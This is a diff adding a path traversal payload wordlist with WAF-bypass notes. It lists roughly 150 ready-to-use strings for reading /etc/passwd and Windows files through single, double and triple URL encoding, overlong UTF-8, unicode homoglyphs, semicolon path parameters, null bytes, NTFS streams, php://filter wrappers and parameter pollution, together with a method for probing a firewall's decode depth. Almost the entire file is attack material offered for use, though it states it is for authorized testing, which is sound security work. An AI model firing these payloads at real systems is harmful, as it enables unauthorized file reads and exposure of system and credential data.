@@ -1,0 +1,216 @@
+# Path Traversal WAF bypass — payloads & techniques
+# Authorized security testing only (CTF, lab, bug bounty scope, red team, owned assets).
+# One payload per line. Lines starting with '#' are comments.
+# Marker: confirm a read by grepping the response for 'root:x:0:0'.
+# Sources: PayloadsAllTheThings (Directory Traversal), SecLists (Fuzzing/LFI),
+#          HackTricks (File Inclusion), PortSwigger, Matan Berson (CSPT encoding
+#          levels), Orange Tsai (Confusion Attacks), WooYun legacy corpus.
+
+####################################################################
+# HOW WAF BYPASS WORKS
+#
+# A WAF inspects the raw request (or a decoded copy) and blocks strings that
+# look like traversal. It fails when:
+#   1. The WAF decodes FEWER times than the app -> use higher encoding.
+#   2. The WAF decodes MORE times than the app -> pad with decoy segments so
+#      the WAF's depth calculation stays positive (Matan Berson technique).
+#   3. The WAF and app use different separators/normalization (\, /, ;, unicode).
+#   4. The WAF matches literal '../' but not an equivalent representation.
+#   5. The WAF only inspects one parameter/position; the app uses another.
+#
+# Workflow: baseline request -> add one bypass layer -> observe block vs pass ->
+# diff response against baseline -> escalate encoding/representation.
+####################################################################
+
+# --- 1. Single URL encoding (bypasses literal ../ match) ---
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+%2e%2e%2F%2e%2e%2F%2e%2e%2Fetc%2Fpasswd
+%2E%2E%2F%2E%2E%2F%2E%2E%2Fetc%2Fpasswd
+
+# --- 2. Double URL encoding (WAF decodes once, app decodes twice) ---
+%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd
+%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc/passwd
+..%252f..%252f..%252f..%252f..%252fetc%252fpasswd
+%252e%252e%252F%252e%252e%252F%252e%252e%252Fetc%252Fpasswd
+%252e%252e%255c%252e%252e%255c%252e%252e%255cetc%255cpasswd
+
+# --- 3. Triple / N-time encoding (multi-decode stack: proxy + framework + lib) ---
+%25252e%25252e%25252f%25252e%25252e%25252f%25252e%25252e%25252fetc%25252fpasswd
+%2525252e%2525252e%2525252f%2525252e%2525252e%2525252fetc%2525252fpasswd
+%25%32%65%25%32%65%25%32%66%25%32%65%25%32%65%25%32%66etc%25%32%66passwd
+
+# --- 4. Slash-only encoding (leave dots literal) ---
+..%2f..%2f..%2f..%2f..%2fetc/passwd
+..%2F..%2F..%2F..%2Fetc/passwd
+..%5c..%5c..%5c..%5cetc%5cpasswd
+..%255c..%255c..%255c..%255cetc%255cpasswd
+
+# --- 5. Backslash / mixed separators (Windows + lax normalizers) ---
+..\..\..\..\..\etc\passwd
+..\..\..\..\..\..\..\..\..\..\etc\passwd
+..\../..\../..\../..\../etc/passwd
+.\\./.\\./.\\./.\\./etc/passwd
+..%5c..%5c..%5c..%5c..%5cetc%5cpasswd
+%2e%2e%5c%2e%2e%5c%2e%2e%5cetc%5cpasswd
+/..\../..\../..\../..\../etc/passwd
+
+# --- 6. Dot variants (WAF matches '..' literally) ---
+.%2e/.%2e/.%2e/.%2e/etc/passwd
+%2e./%2e./%2e./%2e./etc/passwd
+.%2e/%2e./.%2e/%2e./etc/passwd
+.%2e%2f.%2e%2f.%2e%2fetc%2fpasswd
+%2e%2e/%2e%2e/%2e%2e/etc/passwd
+
+# --- 7. Mangled / duplicated (WAF strips '../' once, not recursively) ---
+....//....//....//....//etc/passwd
+....\/....\/....\/....\/etc/passwd
+....//....//....//....//....//....//....//etc/passwd
+..././..././..././..././etc/passwd
+..//..//..//..//etc/passwd
+..../..../..../..../etc/passwd
+....//....//....//....//....//....//....//....//....//....//etc/passwd
+
+# --- 8. Superfluous-slash / normalization tricks ---
+/etc//passwd
+/etc///passwd
+/etc/./passwd
+/./././././././././etc/passwd
+/./etc/passwd
+///etc/passwd
+////etc/passwd
+/etc/passwd/.
+/etc/passwd/./././././././
+
+# --- 9. Unicode encoding (IIS/ASP.NET %uXXXX, fullwidth homoglyphs) ---
+%u002e%u002e%u2215%u002e%u002e%u2215%u002e%u002e%u2215etc/passwd
+%u002e%u002e%u002f%u002e%u002e%u002f%u002e%u002e%u002fetc/passwd
+%u002e%u002e/%u002e%u002e/%u002e%u002e/log.jsp
+%uff0e%uff0e%u2215%uff0e%uff0e%u2215%uff0e%uff0e%u2215etc/passwd
+..%ef%bc%8f..%ef%bc%8f..%ef%bc%8f..%ef%bc%8fetc%ef%bc%8fpasswd
+%ef%bc%8e%ef%bc%8e%ef%bc%8f%ef%bc%8e%ef%bc%8e%ef%bc%8fetc%ef%bc%8fpasswd
+%e2%80%a5%ef%bc%8f%e2%80%a5%ef%bc%8f%e2%80%a5%ef%bc%8fetc%ef%bc%8fpasswd
+%e2%80%a5%ef%b9%a8%e2%80%a5%ef%b9%a8%e2%80%a5%ef%b9%a8etc%ef%b9%a8passwd
+%e2%80%a4%e2%81%84%e2%80%a4%e2%81%84etc%e2%81%84passwd
+
+# --- 10. Overlong UTF-8 encoding (older decoders accept non-canonical bytes) ---
+%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%afetc/passwd
+/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
+..%c0%af../..%c0%af../..%c0%af../..%c0%af../etc/passwd
+/..%c0%af../..%c0%af../..%c0%af../..%c0%af../etc/passwd
+%e0%80%ae%e0%80%ae%e0%80%af%e0%80%ae%e0%80%ae%e0%80%afetc/passwd
+%c0%2e%c0%2e%c0%af%c0%2e%c0%2e%c0%afetc%c0%afpasswd
+%e0%40%ae%e0%40%ae%e0%80%af%e0%40%ae%e0%40%ae%e0%80%afetc/passwd
+%f0%80%80%ae%f0%80%80%ae%f0%80%80%afetc/passwd
+
+# --- 11. Path-parameter / semicolon bypass (Nginx<->Tomcat, Spring, Java) ---
+..;/
+/..;/
+..;/..;/..;/..;/etc/passwd
+/..;/..;/..;/..;/etc/passwd
+..%3b/..%3b/..%3b/etc/passwd
+/..%3b/..%3b/etc/passwd
+/services/pluginscript/..;/..;/..;/getFavicon
+/..%3b/..%3b/..%3b/etc%2fpasswd
+
+# --- 12. NULL byte (defeat appended extension; legacy PHP/Java) ---
+../../../../../../etc/passwd%00
+../../../../../../etc/passwd%00.jpg
+../../../../../../etc/passwd%00.html
+/etc/passwd%00
+/etc/passwd%00.jpg
+/.%00./.%00./etc/passwd
+%2e%2e%00%2f%2e%2e%00%2fetc%2fpasswd
+..%00/..%00/etc/passwd
+..%00%2f..%00%2fetc%2fpasswd
+
+# --- 13. Whitespace / control-char injection ---
+/etc/passwd%20
+/etc/passwd%09
+/etc/passwd%0a
+/etc/passwd%0d
+..%20/%20..%20/%20etc/passwd
+..%09/%09..%09/%09etc/passwd
+..%0a/%0a..%0a/%0aetc/passwd
+%2e%2e%20%2f%2e%2e%20%2fetc%2fpasswd
+
+# --- 14. Depth-calculation bypass (WAF decodes more than app; Matan Berson) ---
+# Pad with decoy dirs the WAF sees but the app does not, keeping WAF depth >= 0.
+a%252fa%252fa%252fa%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+a%252fa%252fa%252fa%252fa%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+a%252fa%252fa%252fa%252fa%252fa%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+%2561%252f%2561%252f%2561%252f..%252f..%252f..%252fetc%252fpasswd
+%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+%252e%252e/%252e%252e/%252e%252e/etc/passwd
+
+# --- 15. Valid-prefix / base-dir inclusion (defeat 'must start with' checks) ---
+/var/www/images/../../../etc/passwd
+/var/www/html/../../../etc/passwd
+/public/../../../../etc/passwd
+/uploads/../../../../etc/passwd
+/images/../../../../etc/passwd
+/static/../../../../etc/passwd
+utils/scripts/../../../../../etc/passwd
+./../../../../etc/passwd
+
+# --- 16. Extension / suffix truncation (app appends '.php' etc.) ---
+../../../../etc/passwd/.
+../../../../etc/passwd%00
+../../../../etc/passwd?
+../../../../etc/passwd#
+../../../../etc/passwd%23
+../../../../etc/passwd%3f
+../../../../etc/passwd.php/.
+../../../../etc/passwd/././././././././
+
+# --- 17. Base64 / wrapper encoding (app decodes before use) ---
+L2V0Yy9wYXNzd2Q=
+Li4vZXRjL3Bhc3N3ZA==
+Li4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vZXRjL3Bhc3N3ZA==
+Li4vLi4vLi4vLi4vZXRjL3Bhc3N3ZA==
+php://filter/convert.base64-encode/resource=/etc/passwd
+php://filter/read=string.rot13/resource=/etc/passwd
+file:///etc/passwd
+url:file:///etc/passwd
+jar:file:///etc/passwd!/
+
+# --- 18. NTFS alternate data stream + Windows trailing chars ---
+/etc/passwd::$DATA
+..%2f..%2fetc%2fpasswd::$DATA
+..\..\etc\passwd::$DATA
+C:\Windows\win.ini::$DATA
+/etc/passwd%20.
+/etc/passwd...
+
+# --- 19. Parameter-position / HPP tricks (WAF checks one param, app uses another) ---
+# Duplicate the parameter; some WAFs inspect the first, some the last.
+#   ?file=good.txt&file=../../../../etc/passwd
+#   ?file=../../../../etc/passwd&file=good.txt
+# Move the payload into a less-inspected position:
+#   path segment:  /download/..%2f..%2f..%2fetc%2fpasswd
+#   header:        X-Original-URL: /../../../../etc/passwd
+#   cookie/body JSON: {"file":"..%2f..%2f..%2fetc%2fpasswd"}
+#   multipart filename: filename="..%2f..%2f..%2fetc%2fpasswd"
+# Try HTTP/2 (h2) vs HTTP/1.1; some WAFs only parse one.
+# Try chunked Transfer-Encoding to split the literal '../' across chunks.
+
+####################################################################
+# NON-PAYLOAD BYPASS NOTES
+#
+# - WAF decode level vs app decode level is the core lever. Probe each level:
+#   send ..%2f, ..%252f, ..%25252f and note which are blocked vs which reach
+#   the app. That reveals both levels.
+# - Case of percent escapes (%2f vs %2F) sometimes evades case-sensitive regex.
+# - Separator confusion: try /, \, %2f, %5c, ;, unicode slash in turn.
+# - Normalization order: if the app normalizes BEFORE the WAF sees it (or vice
+#   versa) a representation may slip through.
+# - Never trust one payload: rotate representation until the response differs
+#   from the baseline block page (status, length, body marker).
+# - Confirm with a stable marker, not a 200: grep for 'root:x:0:0'.
+####################################################################
+
+# --- Legal ---
+# Reading files you are not authorized to read is unauthorized access.
+# Keep testing inside scope and report findings through the agreed channel.
